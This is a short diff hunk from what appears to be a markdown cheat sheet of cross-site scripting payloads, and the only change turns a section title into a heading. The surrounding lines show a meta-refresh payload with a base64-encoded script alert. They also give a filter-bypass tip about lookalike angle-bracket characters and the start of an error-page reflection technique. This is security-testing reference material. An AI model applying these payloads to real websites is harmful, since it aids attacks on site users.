@@ -28,7 +28,7 @@ CONTENT="0;url=data:text/html;base64,PHNjcmlwdD5hbGVydCgndGVzdDMnKTwvc2NyaXB0Pg"
 
 Characters such as ```˂˃```, ```‹›```, ```≤≥```, ```＜＞```, may get mapped to <> by a server and then not get encoded as &lt; &gt;
 ```
-XSS via error page 
+# XSS via error page 
 
 ```http://testsite.test/file_which_not_exist```
 Response: ```Not found: /file_which_not_exist```
